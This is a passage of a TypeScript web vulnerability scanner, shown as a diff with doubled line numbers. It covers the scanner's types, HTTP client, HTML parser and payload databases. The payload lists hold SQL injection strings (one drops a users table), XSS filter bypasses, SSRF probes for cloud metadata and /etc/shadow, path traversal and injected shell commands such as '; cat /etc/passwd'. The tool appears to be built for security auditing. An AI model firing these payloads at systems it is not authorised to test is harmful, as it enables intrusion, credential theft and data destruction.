@@ -1,0 +1,1455 @@
+     1→     1→/**
+     2→     2→ * ============================================================================
+     3→     3→ * NATIVE WEB VULNERABILITY SCANNER ENGINE
+     4→     4→ * ============================================================================
+     5→     5→ * 
+     6→     6→ * 100% Self-Contained Implementation
+     7→     7→ * NO external tools (No Nuclei, No ZAP, No Burp)
+     8→     8→ * Uses native Node.js/Bun HTTP client with custom payload injection
+     9→     9→ * 
+    10→    10→ * Features:
+    11→    11→ * - Custom HTTP/HTTPS client (no fetch wrapper)
+    12→    12→ * - Web crawling and spidering
+    13→    13→ * - HTML/JavaScript parsing for attack surface discovery
+    14→    14→ * - SQL Injection detection (Error-based, Boolean-based, Time-based)
+    15→    15→ * - XSS Detection (Reflected, Stored via pattern analysis)
+    16→    16→ * - SSRF Detection (OOB validation)
+    17→    17→ * - Path Traversal / LFI Detection
+    18→    18→ * - Security Header Analysis
+    19→    19→ * - Technology Stack Fingerprinting
+    20→    20→ * - Form/Parameter Discovery
+    21→    21→ * 
+    22→    22→ * Author: Enterprise Security Audit Platform
+    23→    23→ * Version: 1.0.0
+    24→    24→ * ============================================================================
+    25→    25→ */
+    26→    26→
+    27→    27→import { EventEmitter } from 'events';
+    28→    28→import { request as httpRequest, RequestOptions, IncomingMessage, Agent } from 'http';
+    29→    29→import { request as httpsRequest } from 'https';
+    30→    30→import { URL } from 'url';
+    31→    31→import { lookup } from 'dns/promises';
+    32→    32→
+    33→    33→// ============================================================================
+    34→    34→// TYPE DEFINITIONS
+    35→    35→// ============================================================================
+    36→    36→
+    37→    37→export interface ScanTarget {
+    38→    38→  url: string;
+    39→    39→  method?: 'GET' | 'POST' | 'PUT' | 'DELETE' | 'PATCH';
+    40→    40→  headers?: Record<string, string>;
+    41→    41→  body?: string;
+    42→    42→}
+    43→    43→
+    44→    44→export interface VulnerabilityFinding {
+    45→    45→  id: string;
+    46→    46→  type: VulnType;
+    47→    47→  severity: Severity;
+    48→    48→  title: string;
+    49→    49→  description: string;
+    50→    50→  
+    51→    51→  // Location details
+    52→    52→  url: string;
+    53→    53→  parameter?: string;
+    54→    54→  httpMethod: string;
+    55→    55→  
+    56→    56→  // Evidence
+    57→    57→  payload: string;
+    58→    58→  evidence: string; // Response snippet showing vuln
+    59→    59→  requestDetails: {
+    60→    60→    url: string;
+    61→    61→    method: string;
+    62→    62→    headers: Record<string, string>;
+    63→    63→    body?: string;
+    64→    64→  };
+    65→    65→  responseSnippet: string;
+    66→    66→  
+    67→    67→  // Classification
+    68→    68→  confidence: number; // 0.0-1.0
+    69→    69→  cvssScore?: number;
+    70→    70→  cweId?: string;
+    71→    71→  owaspCategory?: string;
+    72→    72→  remediation?: string;
+    73→    73→  references?: string[];
+    74→    74→  
+    75→    75→  // Verification status
+    76→    76→  verified: boolean;
+    77→    77→  falsePositiveRisk: 'low' | 'medium' | 'high';
+    78→    78→  
+    79→    79→  timestamp: Date;
+    80→    80→}
+    81→    81→
+    82→    82→export type VulnType = 
+    83→    83→  | 'sqli_error'
+    84→    84→  | 'sqli_boolean'
+    85→    85→  | 'sqli_time'
+    86→    86→  | 'xss_reflected'
+    87→    87→  | 'xss_stored'
+    88→    88→  | 'ssrf'
+    89→    89→  | 'path_traversal'
+    90→    90→  | 'lfi'
+    91→    91→  | 'rfi'
+    92→    92→  | 'command_injection'
+    93→    93→  | 'open_redirect'
+    94→    94→  | 'idor'
+    95→    95→  | 'csrf'
+    96→    96→  | 'info_disclosure'
+    97→    97→  | 'security_misconfig'
+    98→    98→  | 'missing_header';
+    99→    99→
+   100→   100→export type Severity = 'critical' | 'high' | 'medium' | 'low' | 'info';
+   101→   101→
+   102→   102→export interface CrawlResult {
+   103→   103→  url: string;
+   104→   104→  statusCode: number;
+   105→   105→  contentType: string;
+   106→   106→  links: string[];
+   107→   107→  forms: FormDefinition[];
+   108→   108→  parameters: ParameterDefinition[];
+   109→   109→  technologies: string[];
+   110→   110→  securityHeaders: SecurityHeaders;
+   111→   111→  cookies: CookieDefinition[];
+   112→   112→}
+   113→   113→
+   114→   114→export interface FormDefinition {
+   115→   115→  action: string;
+   116→   116→  method: 'GET' | 'POST';
+   117→   117→  fields: FormField[];
+   118→   118→  id?: string;
+   119→   119→  name?: string;
+   120→   120→}
+   121→   121→
+   122→   122→export interface FormField {
+   123→   123→  name: string;
+   124→   124→  type: string;
+   125→   125→  value?: string;
+   126→   126→  required?: boolean;
+   127→   127→}
+   128→   128→
+   129→   129→export interface ParameterDefinition {
+   130→   130→  name: string;
+   131→   131→  location: 'query' | 'path' | 'header' | 'cookie' | 'body';
+   132→   132→  type: 'string' | 'number' | 'json' | 'unknown';
+   133→   133→}
+   134→   134→
+   135→   135→export interface SecurityHeaders {
+   136→   136→  'strict-transport-security': boolean;
+   137→   137→  'x-content-type-options': boolean;
+   138→   138→  'x-frame-options': boolean;
+   139→   139→  'x-xss-protection': boolean;
+   140→   140→  'content-security-policy': boolean;
+   141→   141→  'referrer-policy': boolean;
+   142→   142→  'permissions-policy': boolean;
+   143→   143→  'cross-origin-opener-policy': boolean;
+   144→   144→  'cross-origin-resource-policy': boolean;
+   145→   145→  'cache-control': boolean;
+   146→   146→  raw: Record<string, string>;
+   147→   147→}
+   148→   148→
+   149→   149→export interface CookieDefinition {
+   150→   150→  name: string;
+   151→   151→  value: string;
+   152→   152→  httpOnly: boolean;
+   153→   153→  secure: boolean;
+   154→   154→  sameSite: string;
+   155→   155→  domain?: string;
+   156→   156→  path?: string;
+   157→   157→}
+   158→   158→
+   159→   159→export interface WebScanConfig {
+   160→   160→  /** Maximum URLs to crawl */
+   161→   161→  maxUrls?: number;
+   162→   162→  /** Maximum depth for crawling */
+   163→   163→  maxDepth?: number;
+   164→   164→  /** Request timeout in ms */
+   165→   165→  timeout?: number;
+   166→   166→  /** Delay between requests in ms */
+   167→   167→  delay?: number;
+   168→   168→  /** Whether to follow redirects */
+   169→   169→  followRedirects?: boolean;
+   170→   170→  /** User agent to use */
+   171→   171→  userAgent?: string;
+   172→   172→  /** Enable specific scan modules */
+   173→   173→  enableSqli?: boolean;
+   174→   174→  enableXss?: boolean;
+   175→   175→  enableSsrf?: boolean;
+   176→   176→  enablePathTraversal?: boolean;
+   177→   177→  enableHeaderAnalysis?: boolean;
+   178→   178→  /** Custom cookies */
+   179→   179→  cookies?: Record<string, string>;
+   180→   180→  /** Authentication credentials */
+   181→   181→  auth?: { username: string; password: string };
+   182→   182→  /** Scope restrictions */
+   183→   183→  scope?: {
+   184→   184→    allowedDomains?: string[];
+   185→   185→    excludedPaths?: string[];
+   186→   186→  };
+   187→   187→}
+   188→   188→
+   189→   189→// ============================================================================
+   190→   190→// PAYLOAD DATABASES
+   191→   191→// ============================================================================
+   192→   192→
+   193→   193→/** SQL Injection Payloads */
+   194→   194→const SQLI_PAYLOADS = [
+   195→   195→  // Error-based payloads
+   196→   196→  { payload: "'", type: 'error', severity: 'high' as Severity },
+   197→   197→  { payload: '"', type: 'error', severity: 'high' as Severity },
+   198→   198→  { payload: "' OR 1=1--", type: 'error', severity: 'critical' as Severity },
+   199→   199→  { payload: "' OR '1'='1", type: 'error', severity: 'critical' as Severity },
+   200→   200→  { payload: "1' OR '1'='1", type: 'error', severity: 'critical' as Severity },
+   201→   201→  { payload: "') OR ('1'='1", type: 'error', severity: 'critical' as Severity },
+   202→   202→  { payload: "1; DROP TABLE users--", type: 'error', severity: 'critical' as Severity },
+   203→   203→  { payload: "' UNION SELECT NULL--", type: 'error', severity: 'high' as Severity },
+   204→   204→  { payload: "' UNION SELECT NULL,NULL--", type: 'error', severity: 'high' as Severity },
+   205→   205→  { payload: "1' HAVING 1=1--", type: 'error', severity: 'high' as Severity },
+   206→   206→  { payload: "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--", type: 'error', severity: 'critical' as Severity },
+   207→   207→  
+   208→   208→  // Boolean-based payloads
+   209→   209→  { payload: "' AND 1=1--", type: 'boolean', severity: 'high' as Severity },
+   210→   210→  { payload: "' AND 1=2--", type: 'boolean', severity: 'high' as Severity },
+   211→   211→  { payload: "' AND 'a'='a", type: 'boolean', severity: 'high' as Severity },
+   212→   212→  { payload: "' AND 'a'='b", type: 'boolean', severity: 'high' as Severity },
+   213→   213→  { payload: "1 AND 1=1", type: 'boolean', severity: 'high' as Severity },
+   214→   214→  { payload: "1 AND 1=2", type: 'boolean', severity: 'high' as Severity },
+   215→   215→  
+   216→   216→  // Time-based payloads
+   217→   217→  { payload: "'; WAITFOR DELAY '0:0:5'--", type: 'time', severity: 'critical' as Severity },
+   218→   218→  { payload: "' AND SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
+   219→   219→  { payload: "' OR SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
+   220→   220→  { payload: "1); SELECT PG_SLEEP(5)--", type: 'time', severity: 'critical' as Severity },
+   221→   221→  { payload: "1' || DBMS_PIPE.RECEIVE_MESSAGE('A',5)||'", type: 'time', severity: 'critical' as Severity },
+   222→   222→];
+   223→   223→
+   224→   224→/** XSS Payloads */
+   225→   225→const XSS_PAYLOADS = [
+   226→   226→  // Basic reflected XSS
+   227→   227→  { payload: '<script>alert(1)</script>', type: 'reflected' as const, severity: 'high' as Severity },
+   228→   228→  { payload: '<img src=x onerror=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   229→   229→  { payload: '<svg onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   230→   230→  { payload: '<body onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   231→   231→  { payload: 'javascript:alert(1)', type: 'reflected' as const, severity: 'high' as Severity },
+   232→   232→  { payload: '<iframe src="javascript:alert(1)">', type: 'reflected' as const, severity: 'high' as Severity },
+   233→   233→  { payload: '"<script>alert(1)</script>', type: 'reflected' as const, severity: 'high' as Severity },
+   234→   234→  { payload: "'-alert(1)-'", type: 'reflected' as const, severity: 'high' as Severity },
+   235→   235→  { payload: '`<script>alert(1)</script>`', type: 'reflected' as const, severity: 'high' as Severity },
+   236→   236→  
+   237→   237→  // Event handler based
+   238→   238→  { payload: '<img src=1 onmouseover=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   239→   239→  { payload: '<input onfocus=alert(1) autofocus>', type: 'reflected' as const, severity: 'high' as Severity },
+   240→   240→  { payload: '<marquee onstart=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   241→   241→  { payload: '<details open ontoggle=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   242→   242→  
+   243→   243→  // Bypass attempts
+   244→   244→  { payload: '<ScRiPt>alert(1)</ScRiPt>', type: 'reflected' as const, severity: 'high' as Severity },
+   245→   245→  { payload: '<IMG SRC=x ONERROR=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   246→   246→  { payload: '<script/src=data:,alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   247→   247→  { payload: '<svg/onload=alert(1)>', type: 'reflected' as const, severity: 'high' as Severity },
+   248→   248→  { payload: '&#60;script&#62;alert(1)&#60;/script&#62;', type: 'reflected' as const, severity: 'high' as Severity },
+   249→   249→];
+   250→   250→
+   251→   251→/** SSRF Payloads */
+   252→   252→const SSRF_PAYLOADS = [
+   253→   253→  { payload: 'http://127.0.0.1', indicator: '127.0.0.1', severity: 'high' as Severity },
+   254→   254→  { payload: 'http://localhost', indicator: 'localhost', severity: 'high' as Severity },
+   255→   255→  { payload: 'http://[::1]', indicator: '[::1]', severity: 'high' as Severity },
+   256→   256→  { payload: 'http://169.254.169.254/latest/meta-data/', indicator: 'meta-data', severity: 'critical' as Severity },
+   257→   257→  { payload: 'file:///etc/passwd', indicator: 'root:', severity: 'critical' as Severity },
+   258→   258→  { payload: 'file:///etc/shadow', indicator: 'root:', severity: 'critical' as Severity },
+   259→   259→  { payload: 'http://0.0.0.0', indicator: '0.0.0.0', severity: 'high' as Severity },
+   260→   260→  { payload: 'gopher://127.0.0.1:25', indicator: '220', severity: 'high' as Severity },
+   261→   261→  { payload: 'dict://127.0.0.1:6379/INFO', indicator: 'redis_version', severity: 'high' as Severity },
+   262→   262→  { payload: 'http://metadata.google.internal', indicator: 'google', severity: 'high' as Severity },
+   263→   263→];
+   264→   264→
+   265→   265→/** Path Traversal / LFI Payloads */
+   266→   266→const PATH_TRAVERSAL_PAYLOADS = [
+   267→   267→  { payload: '../../../etc/passwd', indicator: 'root:', severity: 'high' as Severity },
+   268→   268→  { payload: '..\\..\\..\\windows\\system32\\drivers\\etc\\hosts', indicator: '#', severity: 'high' as Severity },
+   269→   269→  { payload: '....//....//....//etc/passwd', indicator: 'root:', severity: 'high' as Severity },
+   270→   270→  { payload: '%2e%2e%2fetc%2fpasswd', indicator: 'root:', severity: 'high' as Severity },
+   271→   271→  { payload: '%252e%252e%252fetc%252fpasswd', indicator: 'root:', severity: 'high' as Severity },
+   272→   272→  { payload: '..%00/..%00/..%00/etc/passwd', indicator: 'root:', severity: 'high' as Severity },
+   273→   273→  { payload: '/etc/passwd%00', indicator: 'root:', severity: 'high' as Severity },
+   274→   274→  { payload: '....\/....\/....\/etc/passwd', indicator: 'root:', severity: 'high' as Severity },
+   275→   275→  { payload: '../../../proc/self/environ', indicator: '=', severity: 'high' as Severity },
+   276→   276→  { payload: '../../../var/log/apache2/error.log', indicator: '[error]', severity: 'medium' as Severity },
+   277→   277→  { payload: '../../../../../../windows/win.ini', indicator: '[fonts]', severity: 'medium' as Severity },
+   278→   278→  { payload: 'php://filter/read=convert.base64-encode/resource=index.php', indicator: 'base64', severity: 'high' as Severity },
+   279→   279→  { payload: 'data://text/plain;base64,SSBsb3ZlIFBIUA==', indicator: 'I love PHP', severity: 'high' as Severity },
+   280→   280→  { payload: 'expect://id', indicator: 'uid=', severity: 'critical' as Severity },
+   281→   281→];
+   282→   282→
+   283→   283→/** Command Injection Payloads */
+   284→   284→const CMD_INJECTION_PAYLOADS = [
+   285→   285→  { payload: '; whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   286→   286→  { payload: '| whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   287→   287→  { payload: '&& whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   288→   288→  { payload: '|| whoami', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   289→   289→  { payload: '$(whoami)', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   290→   290→  { payload: '`whoami`', indicators: ['root', 'www-data', 'apache'], severity: 'critical' as Severity },
+   291→   291→  { payload: '; cat /etc/passwd', indicators: ['root:'], severity: 'critical' as Severity },
+   292→   292→  { payload: '| id', indicators: ['uid='], severity: 'critical' as Severity },
+   293→   293→  { payload: '; ping -c 10 127.0.0.1', indicators: ['bytes from'], severity: 'high' as Severity },
+   294→   294→  { payload: '& nslookup test.com &', indicators: ['Address'], severity: 'high' as Severity },
+   295→   295→];
+   296→   296→
+   297→   297→/** Open Redirect Payloads */
+   298→   298→const OPEN_REDIRECT_PAYLOADS = [
+   299→   299→  { payload: '//evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+   300→   300→  { payload: '/\\/evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+   301→   301→  { payload: 'https://evil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+   302→   302→  { payload: '//google.com', indicator: 'google.com', severity: 'low' as Severity },
+   303→   303→  { payload: '%2F%2Fevil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+   304→   304→  { payload: '\u002F\u002Fevil.com', indicator: 'evil.com', severity: 'medium' as Severity },
+   305→   305→];
+   306→   306→
+   307→   307→// ============================================================================
+   308→   308→// ERROR PATTERNS FOR DETECTION
+   309→   309→// ============================================================================
+   310→   310→
+   311→   311→const SQL_ERROR_PATTERNS = [
+   312→   312→  /SQL syntax.*MySQL/i,
+   313→   313→  /Warning.*mysql_/i,
+   314→   314→  /PostgreSQL.*ERROR/i,
+   315→   315→  /Microsoft SQL Server.*error/i,
+   316→   316→  /ORA-\d{5}/i,
+   317→   317→  /SQLite.*error/i,
+   318→   318→  /System\.Data\.SqlClient/i,
+   319→   319→  /PSQLException/i,
+   320→   320→  /Syntax error.*near/i,
+   321→   321→  /unclosed quotation mark/i,
+   322→   322→  /mysql_fetch_array\(\)/i,
+   323→   323→  /valid MySQL result/i,
+   324→   324→  /ODBC SQL Server Driver/i,
+   325→   325→  /JDBC.*SQLException/i,
+   326→   326→  /SQLite3::query/i,
+   327→   327→  /pg_query\(\)/i,
+   328→   328→  /Warning.*pg_/i,
+   329→   329→  /Warning.*mysqli_/i,
+   330→   330→  /Warning.*pdo_/i,
+   331→   331→  /mssql_query\(\)/i,
+   332→   332→  /mysql_num_rows\(\)/i,
+   333→   333→  /Unclosed quotation/i,
+   334→   334→  /SQLSTATE\[/i,
+   335→   335→];
+   336→   336→
+   337→   337→const XSS_INDICATORS = [
+   338→   338→  /<script[^>]*>.*?<\/script>/is,
+   339→   339→  /on(error|load|click|mouse|focus|blur|key|submit|change|input)[^=]*=/i,
+   340→   340→  /javascript:/i,
+   341→   341→  /expression\s*\(/i,
+   342→   342→  /vbscript:/i,
+   343→   343→  /data:\s*text\/html/i,
+   344→   344→  /<iframe[^>]*src\s*=\s*["']?javascript:/i,
+   345→   345→  /<svg[^>]*onload/i,
+   346→   346→  /<img[^>]*onerror/i,
+   347→   347→  /<body[^>]*onload/i,
+   348→   348→];
+   349→   349→
+   350→   350→// ============================================================================
+   351→   351→// CUSTOM HTTP CLIENT
+   352→   352→// ============================================================================
+   353→   353→
+   354→   354→interface HttpResponse {
+   355→   355→  status: number;
+   356→   356→  statusText: string;
+   357→   357→  headers: Record<string, string>;
+   358→   358→  body: string;
+   359→   359→  responseTime: number;
+   360→   360→  redirectedUrl?: string;
+   361→   361→}
+   362→   362→
+   363→   363→class NativeHttpClient {
+   364→   364→  private agent: Agent;
+   365→   365→  private defaultTimeout: number;
+   366→   366→
+   367→   367→  constructor(timeout: number = 30000) {
+   368→   368→    this.agent = new Agent({
+   369→   369→      keepAlive: true,
+   370→   370→      maxSockets: 50,
+   371→   371→      keepAliveMsecs: 30000,
+   372→   372→    });
+   373→   373→    this.defaultTimeout = timeout;
+   374→   374→  }
+   375→   375→
+   376→   376→  /**
+   377→   377→   * Make HTTP/HTTPS request using native Node.js modules
+   378→   378→   */
+   379→   379→  async request(options: RequestOptions | string, body?: string): Promise<HttpResponse> {
+   380→   380→    return new Promise((resolve, reject) => {
+   381→   381→      const startTime = Date.now();
+   382→   382→      
+   383→   383→      // Parse URL if string provided
+   384→   384→      let opts: RequestOptions;
+   385→   385→      if (typeof options === 'string') {
+   386→   386→        const parsedUrl = new URL(options);
+   387→   387→        opts = {
+   388→   388→          hostname: parsedUrl.hostname,
+   389→   389→          port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
+   390→   390→          path: parsedUrl.pathname + parsedUrl.search,
+   391→   391→          method: 'GET',
+   392→   392→          headers: {},
+   393→   393→          protocol: parsedUrl.protocol,
+   394→   394→        };
+   395→   395→      } else {
+   396→   396→        opts = options;
+   397→   397→      }
+   398→   398→
+   399→   399→      // Set defaults
+   400→   400→      opts.timeout = opts.timeout || this.defaultTimeout;
+   401→   401→      opts.headers = opts.headers || {};
+   402→   402→
+   403→   403→      // Choose http or https
+   404→   404→      const requestFn = opts.protocol?.includes('https') ? httpsRequest : httpRequest;
+   405→   405→
+   406→   406→      const req = requestFn(opts, (res: IncomingMessage) => {
+   407→   407→        let data = '';
+   408→   408→        
+   409→   409→        res.on('data', (chunk) => {
+   410→   410→          data += chunk.toString();
+   411→   411→          
+   412→   412→          // Limit response size
+   413→   413→          if (data.length > 10 * 1024 * 1024) { // 10MB limit
+   414→   414→            req.destroy(new Error('Response too large'));
+   415→   415→          }
+   416→   416→        });
+   417→   417→
+   418→   418→        res.on('end', () => {
+   419→   419→          resolve({
+   420→   420→            status: res.statusCode || 0,
+   421→   421→            statusText: res.statusMessage || '',
+   422→   422→            headers: res.headers as Record<string, string>,
+   423→   423→            body: data,
+   424→   424→            responseTime: Date.now() - startTime,
+   425→   425→            redirectedUrl: res.headers.location,
+   426→   426→          });
+   427→   427→        });
+   428→   428→      });
+   429→   429→
+   430→   430→      req.on('error', (err) => {
+   431→   431→        reject(err);
+   432→   432→      });
+   433→   433→
+   434→   434→      req.on('timeout', () => {
+   435→   435→        req.destroy(new Error('Request timeout'));
+   436→   436→      });
+   437→   437→
+   438→   438→      // Write body if present
+   439→   439→      if (body) {
+   440→   440→        req.write(body);
+   441→   441→      }
+   442→   442→
+   443→   443→      req.end();
+   444→   444→    });
+   445→   445→  }
+   446→   446→
+   447→   447→  /**
+   448→   448→   * GET request shorthand
+   449→   449→   */
+   450→   450→  async get(url: string, headers?: Record<string, string>): Promise<HttpResponse> {
+   451→   451→    const parsedUrl = new URL(url);
+   452→   452→    return this.request({
+   453→   453→      hostname: parsedUrl.hostname,
+   454→   454→      port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
+   455→   455→      path: parsedUrl.pathname + parsedUrl.search,
+   456→   456→      method: 'GET',
+   457→   457→      headers: {
+   458→   458→        'User-Agent': 'SecAuditBot/1.0 (Security Audit Platform)',
+   459→   459→        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+   460→   460→        ...headers,
+   461→   461→      },
+   462→   462→    });
+   463→   463→  }
+   464→   464→
+   465→   465→  /**
+   466→   466→   * POST request shorthand
+   467→   467→   */
+   468→   468→  async post(url: string, body: string, headers?: Record<string, string>): Promise<HttpResponse> {
+   469→   469→    const parsedUrl = new URL(url);
+   470→   470→    return this.request({
+   471→   471→      hostname: parsedUrl.hostname,
+   472→   472→      port: parsedUrl.port || (parsedUrl.protocol === 'https:' ? 443 : 80),
+   473→   473→      path: parsedUrl.pathname + parsedUrl.search,
+   474→   474→      method: 'POST',
+   475→   475→      headers: {
+   476→   476→        'User-Agent': 'SecAuditBot/1.0 (Security Audit Platform)',
+   477→   477→        'Content-Type': 'application/x-www-form-urlencoded',
+   478→   478→        'Content-Length': Buffer.byteLength(body),
+   479→   479→        ...headers,
+   480→   480→      },
+   481→   481→    }, body);
+   482→   482→  }
+   483→   483→
+   484→   484→  destroy(): void {
+   485→   485→    this.agent.destroy();
+   486→   486→  }
+   487→   487→}
+   488→   488→
+   489→   489→// ============================================================================
+   490→   490→// HTML PARSER (Lightweight)
+   491→   491→// ============================================================================
+   492→   492→
+   493→   493→class LightweightHtmlParser {
+   494→   494→  static parseForms(html: string, baseUrl: string): FormDefinition[] {
+   495→   495→    const forms: FormDefinition[] = [];
+   496→   496→    
+   497→   497→    // Match form tags with their attributes
+   498→   498→    const formRegex = /<form[^>]*>([\s\S]*?)<\/form>/gi;
+   499→   499→    let formMatch;
+   500→   500→
+   501→   501→    while ((formMatch = formRegex.exec(html)) !== null) {
+   502→   502→      const formTag = formMatch[0];
+   503→   503→      const formBody = formMatch[1];
+   504→   504→      
+   505→   505→      // Extract form attributes
+   506→   506→      const actionMatch = formTag.match(/action=["']([^"']*)["']/i);
+   507→   507→      const methodMatch = formTag.match(/method=["']?((?:GET|POST)["'])?/i);
+   508→   508→      const idMatch = formTag.match(/id=["']([^"']*)["']/i);
+   509→   509→      const nameMatch = formTag.match(/name=["']([^"']*)["']/i);
+   510→   510→
+   511→   511→      // Extract input fields
+   512→   512→      const fields: FormField[] = [];
+   513→   513→      const fieldRegex = /<(?:input|textarea|select|button)[^>]*>/gi;
+   514→   514→      let fieldMatch;
+   515→   515→
+   516→   516→      while ((fieldMatch = fieldRegex.exec(formBody)) !== null) {
+   517→   517→        const fieldTag = fieldMatch[0];
+   518→   518→        const fieldName = fieldTag.match(/name=["']([^"']*)["']/i);
+   519→   519→        const fieldType = fieldTag.match(/type=["']([^"']*)["']/i);
+   520→   520→        const fieldValue = fieldTag.match(/value=["']([^"']*)["']/i);
+   521→   521→
+   522→   522→        if (fieldName && fieldName[1]) {
+   523→   523→          fields.push({
+   524→   524→            name: fieldName[1],
+   525→   525→            type: fieldType ? fieldType[1] : 'text',
+   526→   526→            value: fieldValue ? fieldValue[1] : undefined,
+   527→   527→          });
+   528→   528→        }
+   529→   529→      }
+   530→   530→
+   531→   531→      forms.push({
+   532→   532→        action: actionMatch ? this.resolveUrl(actionMatch[1], baseUrl) : baseUrl,
+   533→   533→        method: (methodMatch ? methodMatch[1].toUpperCase() : 'GET') as 'GET' | 'POST',
+   534→   534→        fields,
+   535→   535→        id: idMatch ? idMatch[1] : undefined,
+   536→   536→        name: nameMatch ? nameMatch[1] : undefined,
+   537→   537→      });
+   538→   538→    }
+   539→   539→
+   540→   540→    return forms;
+   541→   541→  }
+   542→   542→
+   543→   543→  static parseLinks(html: string, baseUrl: string): string[] {
+   544→   544→    const links: Set<string> = new Set();
+   545→   545→    
+   546→   546→    // Match href attributes
+   547→   547→    const hrefRegex = /href=["']([^"']+)["']/gi;
+   548→   548→    let match;
+   549→   549→
+   550→   550→    while ((match = hrefRegex.exec(html)) !== null) {
+   551→   551→      const href = match[1];
+   552→   552→      
+   553→   553→      // Skip javascript:, mailto:, tel:, # anchors
+   554→   554→      if (!href.match(/^(javascript|mailto|tel|#|data):/i)) {
+   555→   555→        links.add(this.resolveUrl(href, baseUrl));
+   556→   556→      }
+   557→   557→    }
+   558→   558→
+   559→   559→    // Match src attributes (for potential navigation)
+   560→   560→    const srcRegex = /src=["']([^"']+)["']/gi;
+   561→   561→    while ((match = srcRegex.exec(html)) !== null) {
+   562→   562→      const src = match[1];
+   563→   563→      if (src.match(/\.(htm|html|php|asp|aspx|jsp)$/i)) {
+   564→   564→        links.add(this.resolveUrl(src, baseUrl));
+   565→   565→      }
+   566→   566→    }
+   567→   567→
+   568→   568→    return Array.from(links);
+   569→   569→  }
+   570→   570→
+   571→   571→  static extractParameters(url: string): ParameterDefinition[] {
+   572→   572→    const params: ParameterDefinition[] = [];
+   573→   573→    
+   574→   574→    try {
+   575→   575→      const parsedUrl = new URL(url);
+   576→   576→      
+   577→   577→      for (const [key] of parsedUrl.searchParams.entries()) {
+   578→   578→        params.push({
+   579→   579→          name: key,
+   580→   580→          location: 'query',
+   581→   581→          type: 'string',
+   582→   582→        });
+   583→   583→      }
+   584→   584→    } catch {
+   585→   585→      // Invalid URL
+   586→   586→    }
+   587→   587→
+   588→   588→    return params;
+   589→   589→  }
+   590→   590→
+   591→   591→  static detectTechnologies(headers: Record<string, string>, html: string): string[] {
+   592→   592→    const techs: string[] = [];
+   593→   593→
+   594→   594→    // Server header
+   595→   595→    const server = headers['server']?.toLowerCase() || '';
+   596→   596→    if (server.includes('apache')) techs.push('Apache');
+   597→   597→    if (server.includes('nginx')) techs.push('nginx');
+   598→   598→    if (server.includes('iis')) techs.push('IIS');
+   599→   599→    if (server.includes('cloudflare')) techs.push('Cloudflare');
+   600→   600→
+   601→   601→    // X-Powered-By header
+   602→   602→    const poweredBy = headers['x-powered-by']?.toLowerCase() || '';
+   603→   603→    if (poweredBy.includes('express')) techs.push('Express.js');
+   604→   604→    if (poweredBy.includes('php')) techs.push('PHP');
+   605→   605→    if (poweredBy.includes('asp.net')) techs.push('ASP.NET');
+   606→   606→    if (poweredBy.includes('next.js')) techs.push('Next.js');
+   607→   607→
+   608→   608→    // HTML meta tags
+   609→   609→    if (html.includes('wp-content')) techs.push('WordPress');
+   610→   610→    if (html.includes('woocommerce')) techs.push('WooCommerce');
+   611→   611→    if (html.includes('react')) techs.push('React');
+   612→   612→    if (html.includes('angular')) techs.push('Angular');
+   613→   613→    if (html.includes('vue')) techs.push('Vue.js');
+   614→   614→    if (html.includes('jquery')) techs.push('jQuery');
+   615→   615→    if (html.includes('bootstrap')) techs.push('Bootstrap');
+   616→   616→    if (html.includes('laravel')) techs.push('Laravel');
+   617→   617→    if (html.includes('django')) techs.push('Django');
+   618→   618→    if (html.includes('rails')) techs.push('Ruby on Rails');
+   619→   619→    if (html.includes('drupal')) techs.push('Drupal');
+   620→   620→    if (html.includes('joomla')) techs.push('Joomla');
+   621→   621→
+   622→   622→    // Script sources
+   623→   623→    const scriptRegex = /src=["']([^"']*?(?:jquery|react|angular|vue|bootstrap)[^"']*)["']/gi;
+   624→   624→    let scriptMatch;
+   625→   625→    while ((scriptMatch = scriptRegex.exec(html)) !== null) {
+   626→   626→      const lib = scriptMatch[1].match(/(jquery|react|angular|vue|bootstrap)/i);
+   627→   627→      if (lib && !techs.some(t => t.toLowerCase().includes(lib[1].toLowerCase()))) {
+   628→   628→        techs.push(lib[1].charAt(0).toUpperCase() + lib[1].slice(1));
+   629→   629→      }
+   630→   630→    }
+   631→   631→
+   632→   632→    return [...new Set(techs)];
+   633→   633→  }
+   634→   634→
+   635→   635→  static analyzeSecurityHeaders(headers: Record<string, string>): SecurityHeaders {
+   636→   636→    const h = Object.keys(headers).reduce((acc, key) => {
+   637→   637→      acc[key.toLowerCase()] = headers[key];
+   638→   638→      return acc;
+   639→   639→    }, {} as Record<string, string>);
+   640→   640→
+   641→   641→    return {
+   642→   642→      'strict-transport-security': !!h['strict-transport-security'],
+   643→   643→      'x-content-type-options': !!h['x-content-type-options'],
+   644→   644→      'x-frame-options': !!h['x-frame-options'],
+   645→   645→      'x-xss-protection': !!h['x-xss-protection'],
+   646→   646→      'content-security-policy': !!h['content-security-policy'],
+   647→   647→      'referrer-policy': !!h['referrer-policy'],
+   648→   648→      'permissions-policy': !!h['permissions-policy'] || !!h['feature-policy'],
+   649→   649→      'cross-origin-opener-policy': !!h['cross-origin-opener-policy'],
+   650→   650→      'cross-origin-resource-policy': !!h['cross-origin-resource-policy'],
+   651→   651→      'cache-control': !!h['cache-control'],
